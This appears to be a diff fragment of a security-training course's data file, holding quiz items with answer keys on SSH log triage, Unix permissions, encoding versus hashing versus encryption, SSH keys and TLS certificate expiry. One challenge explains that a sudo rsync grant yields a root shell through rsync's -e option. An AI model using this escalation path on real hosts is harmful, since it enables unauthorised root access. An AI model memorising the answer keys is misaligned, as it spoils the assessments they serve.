+            { q: "Build the timeline from the artifact: which single line marks the transition from background noise to incident?", o: ["The first 'Invalid user postgres' — every incident starts at the first scan packet", "The 'Accepted password for deploy from 198.51.100.24' — the scanning IP obtained a working session", "The 'sudo ... COMMAND=/usr/bin/apt update' — root command execution proves compromise", "The 'Failed password for root' — root was the true target all along"], a: 1, why: "Failed attempts are noise; a successful login from the same external IP is the first confirmed state change." },
+            { q: "Deploy normally authenticates with a publickey from 10.0.0.23. What does the 00:07:44 line change about that assumption?", o: ["Nothing — publickey and password logins are interchangeable for service accounts", "Password authentication succeeded for a key-only account from the external scanner's address — a new access path", "The publickey login at 23:44:59 must have failed first, forcing the password fallback", "The ssh2 protocol negotiated a weaker cipher for the password session"], a: 1, why: "A second authentication method succeeding from an unexpected source means either the password leaked or policy allows what you assumed it did not." },
+            { q: "You must preserve tonight's evidence before the on-call engineer 'fixes' db01. Which action is right?", o: ["Copy auth.log to the central collector now — anyone with root can edit local files", "Rotate auth.log first so tomorrow's file starts clean and readable", "Delete the failed-password lines to cut noise before copying the file", "chmod 600 auth.log so only root can read the evidence at rest"], a: 0, why: "Off-host copies survive a compromised host; rotation, deletion, and permission tightening all happen under the control of whoever holds root." },
+          ],
+        },
+      ],
+      challenge: [
+        { q: "auth.log shows a burst of 'Failed password for root' from 198.51.100.24 ending at 23:41, then 'Accepted password for deploy' from the same IP at 00:07. What is the decisive follow-up check?", ctx: `May 12 23:41:31 db01 sshd[8812]: Failed password for root from 198.51.100.24 port 33062 ssh2\nMay 13 00:07:44 db01 sshd[8901]: Accepted password for deploy from 198.51.100.24 port 33901 ssh2`, o: ["Check /etc/crontab — the burst pattern matches a scheduled job", "Check what the deploy session did after 00:07:44 — commands, escalations, new keys", "Check disk space — repeated failures indicate a full auth.log partition", "Check resolv.conf — the source IP may be a stale DNS entry"], a: 1, why: "A stopped burst followed by a success from the same source means the question is no longer 'did they get in' but 'what did they do next'." },
+        { q: "In the /srv/deploy listing, app.conf is -rw-r----- deploy:webteam and its parent directory is drwxr-x--- deploy:webteam. Can a user outside webteam read README inside that directory?", o: ["No — the directory's --- for others blocks traversal, even though README is world-readable", "Yes — README's r-- for others overrides the directory's group restriction", "Only if the kernel falls back to other bits after failing the group check", "Only when the read happens through deploy-helper's setuid path"], a: 0, why: "Directory execute is required to traverse into the file; without it, the file's own bits are unreachable — permission checks stack along the path." },
+        { q: "A sudoers line grants '(root) NOPASSWD: /usr/bin/rsync' to svc_backup, whose shell is /usr/sbin/nologin. An attacker with that account's key wants root. What is the realistic path?", o: ["Log in interactively, then su to root using the NOPASSWD entry as the password", "Invoke sudo rsync with arguments that launch a shell — the entry authorizes any invocation of the binary", "Change the shell in /etc/passwd first, since nologin blocks sudo entirely", "Wait for backup.timer to run rsync and inherit its root context"], a: 1, why: "sudo matches the command path; rsync's -e option executes a program of the caller's choosing, turning any rsync grant into a root shell." },
+        { q: "systemctl list-timers shows backup.timer and apt-daily.timer; crontab -l shows a nightly curl piped to sh. On a host where both fire at 03:00, which source do you treat as attacker-controlled and why?", o: ["The timers — systemd units are written by anyone with file access", "The crontab entry — it executes code fetched from an external IP, unreviewed by packaging", "Neither — both are authenticated configuration with the same trust level", "Both equally — anything on a schedule is malicious until proven otherwise"], a: 1, why: "Packaged timers carry provenance and review; a user crontab pulling remote code nightly has neither, which is the difference that matters." },
+        { q: "An admin proposes rotating logs nightly on db01 instead of shipping auth.log to the collector, to 'preserve evidence better.' What is wrong with that trade?", o: ["Rotation compresses logs, which destroys the timestamps auditors need", "Local rotation keeps every copy on the host — a rooted attacker can edit or truncate all of it", "Rotation breaks sudo's ability to write new entries to auth.log", "The collector cannot parse rotated files, so evidence would be lost twice"], a: 1, why: "Evidence value comes from being beyond the attacker's reach; rotation improves retention on the very host that was compromised." },
+      ],
+    },
+    {
+      id: "crypto",
+      title: "Cryptography Basics",
+      code: "CRP",
+      skill: "Given a base64 string, a SHA-256 digest, and ciphertext of the same file, identify which is which and state what each protects against",
+      blurb: "Encoding, hashing, keys, certificates — and why each one is not the others.",
+      tags: "base64 encoding hashing sha256 aes encryption symmetric asymmetric rsa ed25519 key exchange diffie-hellman pki tls certificate x509 expiry",
+      subs: [
+        {
+          id: "kinds", title: "Encoding vs hashing vs encryption", mins: 6,
+          intro: `<p>Three operations get confused daily: <strong>encoding</strong> (base64) is reversible by anyone, <strong>hashing</strong> (SHA-256) is a one-way fingerprint for verification, and <strong>encryption</strong> (AES) is reversible only with a key. Watching all three applied to the same 11-byte file makes the differences impossible to unsee.</p>`,
+          artifact: {
+            caption: "the same 11-byte file, three operations",
+            type: "terminal",
+            body: `$ printf 'secretpass1' &gt; note.txt        # 11 bytes\n$ base64 note.txt\nc2VjcmV0cGFzczE=\n$ sha256sum note.txt\nd66086d3dad88379ae3aa038282b3978574132262d4b8505660ab78c2e2ae27e  note.txt\n$ openssl enc -aes-256-cbc -pbkdf2 -salt -in note.txt -out note.enc -pass pass:spring-meadow-7\n$ od -A x -t x1z note.enc | head -2\n000000 53 61 6c 74 65 64 5f 5f 7a df 9e 76 a0 63 0e d0  &gt;Salted__z..v.c..&lt;\n000010 7c de c5 d8 f9 7e c0 cc e1 72 be 9c b5 fd f6 84  <span class="err"># binary ciphertext — reversible only with the key</span>`,
+            notes: `<p><span class="an">Key</span>The base64 string decodes with no secret — it is transport formatting, not protection. The digest verifies the file later but cannot be run backwards to recover the input. Only <strong>note.enc</strong> is confidential, and only while the passphrase stays secret.</p>`,
+          },
+          diagram: {
+            title: "Three operations, three reversibilities",
+            svg: `<svg viewBox="0 0 720 180" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="300" y="15" width="120" height="34" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="37" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">note.txt</text><line x1="320" y1="49" x2="120" y2="90" stroke="hsl(217 32% 30%)"/><line x1="360" y1="49" x2="360" y2="90" stroke="hsl(217 32% 30%)"/><line x1="400" y1="49" x2="600" y2="90" stroke="hsl(217 32% 30%)"/><rect x="30" y="90" width="180" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="120" y="112" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">base64</text><text x="120" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">anyone decodes</text><rect x="270" y="90" width="180" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="112" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">sha256</text><text x="360" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">no reverse path</text><rect x="510" y="90" width="180" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="600" y="112" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="12">aes-256-cbc</text><text x="600" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">key required</text></svg>`,
+          },
+          recall: `base64 = reversible by anyone. sha256 = one-way fingerprint. AES ciphertext = reversible with the key only. 'Encoded' is never a synonym for 'encrypted'.`,
+          quiz: [
+            { q: "A teammate pastes the base64 string from the artifact into a ticket labeled 'encrypted password'. What is the actual risk?", o: ["None — base64 requires a decryption key that only the ticket system holds", "Anyone who reads the ticket can decode it — base64 is reversible without any secret", "Base64 corrupts passwords; the value must be hex-encoded before storage", "The digest should have been used to decrypt it before pasting"], a: 1, why: "c2VjcmV0cGFzczE= is plain 'secretpass1'; encoding changes the representation, never the secrecy." },
+            { q: "You re-run sha256sum on note.txt tomorrow and get a different digest than the artifact's. What does that prove, and what does it not?", o: ["The file changed; it does not reveal what the original contents were", "The file was encrypted; the digest decrypts to show the old contents", "The hash algorithm failed; switch to MD5 for stability", "Nothing — sha256 output is randomized on every run by design"], a: 0, why: "A digest is a deterministic fingerprint: a mismatch means different input, and the one-way property is exactly why the original stays unknown." },
+            { q: "Which pairing of the artifact's three outputs to their properties is correct?", o: ["base64 — one-way; sha256 — key-required; ciphertext — anyone reverses", "base64 — anyone reverses; sha256 — one-way; ciphertext — key-required", "base64 — key-required; sha256 — anyone reverses; ciphertext — one-way", "All three are one-way transforms that cannot be inverted by anyone"], a: 1, why: "Encoding is representation, hashing is a one-way fingerprint, and only encryption ties recovery to a secret." },
+          ],
+        },
+        {
+          id: "symmetric", title: "Symmetric encryption & AES", mins: 7,
+          intro: `<p>Symmetric ciphers use one shared key for both directions: <strong>AES</strong> is the standard, at 128- or 256-bit, in modes such as CBC or GCM. The mathematics is solved; the operational hard part is distributing that single key to both sides without anyone else observing it. Every shared-key rotation problem traces back to that constraint.</p>`,
+          artifact: {
+            caption: "openssl enc round-trip with a shared passphrase",
+            type: "terminal",
+            body: `$ openssl enc -aes-256-cbc -pbkdf2 -salt -in note.txt -out note.enc -pass pass:spring-meadow-7\n$ od -A x -t x1z note.enc | head -1\n000000 53 61 6c 74 65 64 5f 5f 7a df 9e 76 a0 63 0e d0  <span class="hl"># Salted__ + 8-byte random salt, then ciphertext</span>\n$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-7\nsecretpass1\n<span class="err">$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-6\nbad decrypt</span>`,
+            notes: `<p><span class="an">Read</span>Same key both directions: encrypt with <strong>spring-meadow-7</strong>, decrypt with it, and a one-character typo fails loudly with <strong>bad decrypt</strong>. The <code>Salted__</code> header means a fresh random salt per file, so identical plaintexts yield different ciphertexts — but both sides still needed the passphrase shared beforehand.</p>`,
+          },
+          recall: `One shared key, both directions. Salted__ = random per-file salt, so identical plaintexts differ. Wrong key = bad decrypt. Key distribution is the hard part.`,
+          quiz: [
+            { q: "Your team encrypts every backup with the shared passphrase from the artifact. A contractor who knew it leaves the company. What is the operational cost?", o: ["Re-encrypt the backups — the shared key must be treated as known to the leaver", "Nothing — openssl salts each file, so old keys expire automatically", "Only the PBKDF2 iteration count changes; existing ciphertext stays valid", "Rotate the salt on each archive — the salt is the real secret"], a: 0, why: "Anyone who ever held a symmetric key can decrypt everything made with it; rotation means re-encrypting, and the salt is public by design." },
+            { q: "The restore runbook decrypts with 'spring-meadow-6' and fails with 'bad decrypt'. What does the error tell you about the note.enc file itself?", o: ["The file is corrupt — no password could ever decrypt it now", "The file is intact; a wrong key yields garbage that fails the padding check", "The embedded salt mismatched — re-run with the salt printed in the header", "The key length is wrong; 256-bit keys cannot open 128-bit archives"], a: 1, why: "CBC decryption checks padding against the derived keystream; a wrong key almost always produces invalid padding while leaving the file untouched." },
+            { q: "Two backups of identical note.txt content produce different note.enc files. Why?", o: ["openssl derives the key from a fresh random salt each run, so the keystream differs", "AES-256 randomizes its output internally on every encryption", "CBC mode rewrites the key material after each block it processes", "Filesystem compression reorders bytes before the cipher sees them"], a: 0, why: "The Salted__ header carries a per-file random salt fed into key derivation; the cipher itself is deterministic for a given key, IV, and input." },
+          ],
+        },
+        {
+          id: "asym", title: "Asymmetric crypto & key exchange", mins: 7,
+          intro: `<p>Asymmetric crypto uses a matched pair: the <strong>public key</strong> is shareable, the <strong>private key</strong> never leaves its owner. Diffie-Hellman-style exchange and signature schemes solve the two problems symmetric crypto cannot: agreeing on a secret over a hostile wire, and proving who sent what. SSH's login flow shows both in one transcript.</p>`,
+          artifact: {
+            caption: "ssh key pair + first connection to db01",
+            type: "terminal",
+            body: `$ ssh-keygen -t ed25519 -f ~/.ssh/db01_key -N ''\nGenerating public/private ed25519 key pair.\n$ ssh-keygen -y -f ~/.ssh/db01_key        <span class="cm"># derive the public half</span>\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB... deploy@workstation\n$ ssh -i ~/.ssh/db01_key deploy@db01\n<span class="hl">The authenticity of host 'db01' can't be established. ED25519 key fingerprint is SHA256:t3F+...</span>\nAre you sure you want to continue connecting (yes/no)?`,
+            notes: `<p><span class="an">Read</span>Two key checks in one transcript: the client proves itself to the server by signing a challenge with the <strong>private</strong> key, which is never transmitted. Meanwhile the server presents an ed25519 host key the client has never seen — the prompt asks you to trust an unseen fingerprint, and accepting it blindly is the known weakness (TOFU) a man-in-the-middle exploits.</p>`,
+          },
+          diagram: {
+            title: "Agreeing on a secret without sending it",
+            svg: `<svg viewBox="0 0 720 180" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="60" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="125" y="84" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">deploy@workstation</text><text x="125" y="102" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">private key stays here</text><rect x="510" y="60" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="595" y="84" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">db01</text><text x="595" y="102" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">host key + challenge</text><line x1="210" y1="80" x2="510" y2="80" stroke="hsl(142 76% 36%)"/><polygon points="510,80 500,75 500,85" fill="hsl(142 76% 36%)"/><text x="360" y="70" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="11">public halves + signatures only</text><rect x="250" y="120" width="220" height="40" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="145" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">both sides derive the same session key</text></svg>`,
+          },
+          recall: `Public key = shareable. Private key = never transmitted, proves identity by signing. First-connection fingerprint prompt = TOFU; verify out-of-band or a MITM can sit in the middle.`,
+          quiz: [
+            { q: "The artifact derives the public half from the private file with ssh-keygen -y. Can the reverse be done?", o: ["Yes — the pair is symmetric, so either file regenerates the other", "No — deriving the private key from the public half is computationally infeasible; that asymmetry is the design", "Yes, but only for ed25519 keys, not for RSA pairs", "Only with the fingerprint string shown at first connection"], a: 1, why: "The entire scheme rests on the public key revealing nothing usable about the private one; derivation runs one way only." },
+            { q: "A teammate answers 'yes' to the fingerprint prompt from the artifact while on hotel Wi-Fi. What risk did accepting introduce?", o: ["Their private key was transmitted to the server during the handshake", "An attacker presenting their own host key could be silently trusted — the fingerprint was never verified out-of-band", "ed25519 host keys cannot be spoofed, so the acceptance was harmless", "The known_hosts file was deleted, forcing regeneration of all keys"], a: 1, why: "TOFU means the first answer sets trust; without comparing the fingerprint through a second channel, a man-in-the-middle's key becomes 'the' server." },
+            { q: "Why does SSH authenticate with asymmetric keys instead of transmitting a shared password?", o: ["Passwords are slower to hash than ed25519 signatures are to verify", "The private key never crosses the wire, so a captured session reveals nothing reusable", "Servers cannot store password hashes securely at scale", "The ssh2 protocol forbids password exchange during the handshake"], a: 1, why: "A signature proves possession without disclosing the secret; a password typed into a compromised session is captured in full." },
+          ],
+        },
+        {
+          id: "pki", title: "PKI, certificates & TLS basics", mins: 7,
+          intro: `<p>TLS answers 'who are you, really' with certificates: a certificate authority signs your public key, clients trust the CA, and the chain closes. <code>openssl s_client -brief</code> exposes that chain — issuer, dates, verification result — and is the fastest way to debug the most common TLS outage: expiry.</p>`,
+          artifact: {
+            caption: "openssl s_client -connect shop.example.com:443 -brief",
+            type: "terminal",
+            body: `$ date\nTue May 12 09:00:00 UTC 2026\n$ openssl s_client -connect shop.example.com:443 -brief &lt;/dev/null\nCONNECTION ESTABLISHED\nProtocol version: TLSv1.3\nCiphersuite: TLS_AES_256_GCM_SHA384\nPeer certificate:\n subject  CN=shop.example.com\n issuer   CN=R3, O=Let's Encrypt\n<span class="err"> Not after: Apr  2 12:00:00 2026 GMT</span>\n<span class="hl"> Verification error: certificate has expired</span>`,
+            notes: `<p><span class="an">Read</span>The chain itself is healthy — Let's Encrypt's R3 issued it and TLS 1.3 negotiated cleanly — but <strong>Not after</strong> is six weeks past today's date, so verification fails. Expiry is the single most common TLS outage, which is why automated renewal (ACME) exists.</p>`,
+          },
+          recall: `A cert binds a name to a public key, vouched for by a CA chain. s_client -brief shows issuer, dates, verification. Expired 'Not after' = failed verification, even though the connection still establishes.`,
+          quiz: [
+            { q: "Browsers block shop.example.com with a certificate warning. Using the artifact, what is the actual fault?", o: ["The CA is untrusted — Let's Encrypt roots are missing from the store", "The certificate passed its Not after date six weeks ago — renew it", "TLS 1.3 was negotiated, but the server disabled it mid-handshake", "The ciphersuite AES-256-GCM is deprecated and rejected by clients"], a: 1, why: "Issuer and protocol lines are healthy; the only failure is the validity window ending before today's date." },
+            { q: "A developer proposes 'self-sign the certificate, the warning goes away.' Why does that not fix the trust problem?", o: ["Self-signed certificates always expire faster than CA-issued ones", "Browsers trust CAs, not the server's own claim — a self-signed chain has no trusted issuer to verify against", "Self-signing disables TLS 1.3 negotiation on most stacks", "The SAN field cannot carry a name on a self-signed certificate"], a: 1, why: "Trust flows from a chain to a root the client already holds; a self-signed cert vouches for itself, which is precisely what clients refuse to accept." },
+            { q: "A monitoring check reports 'certificate healthy' because it greps for the string 'Verification' in s_client output. What does it miss in this artifact?", o: ["Nothing — any Verification line proves the date was valid", "The check matches the error line too — 'Verification error: certificate has expired' contains the string and passes", "It misses the ciphersuite strength reported above the certificate", "It misses the SAN entries for the other hostnames on the cert"], a: 1, why: "Grep-for-a-word checks pass on failures that mention the word; the check must assert on the OK/absence-of-error case specifically." },
+          ],
+        },
+      ],
+      challenge: [
+        { q: "A backup script stores 'the encrypted password' as c2VjcmV0cGFzczE= in a config file. What is the correct review finding?", o: ["The value is properly protected — base64 output cannot be reversed without a key", "The value is encoded, not encrypted; anyone who reads the config can decode it", "The value is hashed, so it should be verified rather than decoded at runtime", "The value must be re-encoded with a salt before it is safe to store"], a: 1, why: "Base64 is representation with zero secrecy; a stored credential needs encryption or a proper secret store, not an encoding." },
+        { q: "note.txt hashes to d66086d3...ae27e and note.enc decrypts to 'secretpass1' with spring-meadow-7. What changes if you re-encrypt the same plaintext with the same passphrase?", ctx: `$ sha256sum note.txt\nd66086d3dad88379ae3aa038282b3978574132262d4b8505660ab78c2e2ae27e  note.txt\n$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-7\nsecretpass1`, o: ["The ciphertext will be identical — the key and plaintext fully determine it", "The ciphertext will differ — the per-file random salt changes the derived key", "The digest will change while the ciphertext stays the same", "Nothing changes — openssl refuses to encrypt identical input twice"], a: 1, why: "The Salted__ header carries a fresh random salt per run, so key derivation and therefore the ciphertext differ even for identical input." },
+        { q: "During an SSH outage, a teammate re-runs the first connection to db01 and accepts a changed host-key fingerprint without checking. What is the concrete exposure?", o: ["The client re-sends its private key to the new host key's owner", "A man-in-the-middle presenting its own host key is now trusted as db01", "The known_hosts entry for db01 is permanently deleted by the client", "ed25519 fingerprints change on every reboot, so the event is normal"], a: 1, why: "A changed fingerprint can mean a rebuilt server or an interception; accepting without out-of-band verification hands trust to whoever answered." },
+        { q: "s_client shows issuer CN=R3, O=Let's Encrypt, Not after Apr 2 2026, and today is May 12 2026. Management asks why the site works internally but browsers warn externally.", o: ["The internal trust store still holds the expired root, masking the warning", "Internal clients may skip or suppress verification; external browsers enforce the Not after date and fail", "The issuer R3 only validates traffic that stays inside the network", "TLS 1.3 negotiation differs between internal and external paths"], a: 1, why: "Expiry fails any client that actually verifies; 'it works internally' points to verification being skipped there, not to a different certificate." },
+        { q: "Which one-line recall correctly separates the three artifact outputs from this module — c2VjcmV0cGFzczE=, d66086d3...ae27e, and the Salted__ note.enc?", o: ["All three are one-way outputs; only length distinguishes them", "base64 = anyone reverses; sha256 = one-way; note.enc = key-required", "base64 = one-way; sha256 = key-required; note.enc = anyone reverses", "All three are encrypted forms; the difference is which tool reverses them"], a: 1, why: "Encoding is representation, hashing is a fingerprint, encryption is secret-gated reversal — the recall line must keep those three separate." },
+      ],
+    },
+  ],
+});
